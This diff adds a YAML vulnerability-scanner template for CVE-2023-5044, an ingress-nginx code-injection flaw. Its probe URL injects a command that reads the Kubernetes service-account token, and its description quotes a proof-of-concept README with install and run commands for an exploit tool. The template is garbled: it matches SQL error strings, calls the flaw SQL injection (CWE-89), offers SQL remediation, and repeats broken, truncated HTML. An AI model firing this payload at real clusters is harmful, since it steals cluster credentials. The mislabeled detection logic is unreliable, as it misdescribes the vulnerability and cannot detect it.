@@ -1,0 +1,116 @@
+Id:
+VulnIde: 'vuln-Tss-5977'
+Name: 'cve-2023-5044-Ingress-nginx permanent-redirect 代码注入漏洞(CVE-2023-5044)'
+CVEId: 'cve-2023-5044'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/4armed?cmd=cat+%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2023-5044-Ingress-nginx permanent-redirect 代码注入漏洞(CVE-2023-5044)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2023-5044 Ingress Nginx漏洞利用概念验证%3C/h1%3E
+  %3Cp%3E这是一个快速Go程序，用于利用Ingress Nginx控制器中最近的UTE。%3C/p%3E
+  %3Cp%3E有关如何做到这一点的详细信息已经在Rory McCune的博客[https://raesene.github.io/blog/2023/10/29/exploiting-CVE-2023-5044/]（https://raesene.github.io/blog/2023/10/29/exploiting-CVE-2023-5044/）中发布，这只是稍微自动化了该过程并清理了漏洞利用，使其成为一个更灵活、通用的远程代码执行有效负载。%3C/p%3E
+  %3Ch3%3E# 安装%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E% go install github.com/4armed/cve-2023-5044@latest
+  %3C/pre%3E
+  %3Ch3%3E# 测试集群%3C/h3%3E
+  %3Cp%3E您需要一个集群来运行它，运行ingress-nginx（obvs）的易受攻击版本。如果您没有要测试的集群，则可以通过克隆此存储库并使用部署文件夹中的Makefile来创建Kind集群。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E% git clone github.com/4armed/cve-2023-5044
+  % cd cve-2023-5044/deploy && make up
+  %3C/pre%3E
+  %3Cp%3E如果您保留“kind.yaml”文件，您将有一个集群绑定到端口30080和30443上的本地主机。%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E% cve-2023-5044 run -u http://localhost:30080
+  2024/01/17 14:10:48 INFO checking permissions
+  2024/01/17 14:10:48 INFO created ingress object namespace=default name=forearmed-poc-hm48l
+  2024/01/17 14:10:48 INFO exploit at http://localhost:30080/4armed?cmd=cat+%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken"
+  %3C/pre%3
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-10947）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110947
+  https://github.com/4ARMED/cve-2023-5044
+  https://raesene.github.io/blog/2023/10/29/exploiting-CVE-2023-5044/]（https://raesene.github.io/blog/2023/10/29/exploiting-CVE-2023-5044/）中发布，这只是稍微自动化了该过程并清理了漏洞利用，使其成为一个更灵活、通用的远程代码执行有效负载。%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2023-5044-Ingress-nginx permanent-redirect 代码注入漏洞(CVE-2023-5044)
+    Description: |
+      【语料描述】cve-2023-5044-Ingress-nginx permanent-redirect 代码注入漏洞(CVE-2023-5044)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2023-5044 Ingress Nginx漏洞利用概念验证%3C/h1%3E
+      %3Cp%3E这是一个快速Go程序，用于利用Ingress Nginx控制器中最近的UTE。%3C/p%3E
+      %3Cp%3E有关如何做到这一点的详细信息已经在Rory McCune的博客[https://raesene.github.io/blog/2023/10/29/exploiting-CVE-2023-5044/]（https://raesene.github.io/blog/2023/10/29/exploiting-CVE-2023-5044/）中发布，这只是稍微自动化了该过程并清理了漏洞利用，使其成为一个更灵活、通用的远程代码执行有效负载。%3C/p%3E
+      %3Ch3%3E# 安装%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E% go install github.com/4armed/cve-2023-5044@latest
+      %3C/pre%3E
+      %3Ch3%3E# 测试集群%3C/h3%3E
+      %3Cp%3E您需要一个集群来运行它，运行ingress-nginx（obvs）的易受攻击版本。如果您没有要测试的集群，则可以通过克隆此存储库并使用部署文件夹中的Makefile来创建Kind集群。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E% git clone github.com/4armed/cve-2023-5044
+      % cd cve-2023-5044/deploy && make up
+      %3C/pre%3E
+      %3Cp%3E如果您保留“kind.yaml”文件，您将有一个集群绑定到端口30080和30443上的本地主机。%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E% cve-2023-5044 run -u http://localhost:30080
+      2024/01/17 14:10:48 INFO checking permissions
+      2024/01/17 14:10:48 INFO created ingress object namespace=default name=forearmed-poc-hm48l
+      2024/01/17 14:10:48 INFO exploit at http://localhost:30080/4armed?cmd=cat+%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken"
+      %3C/pre%3
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-10947）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-10947)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-10947). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
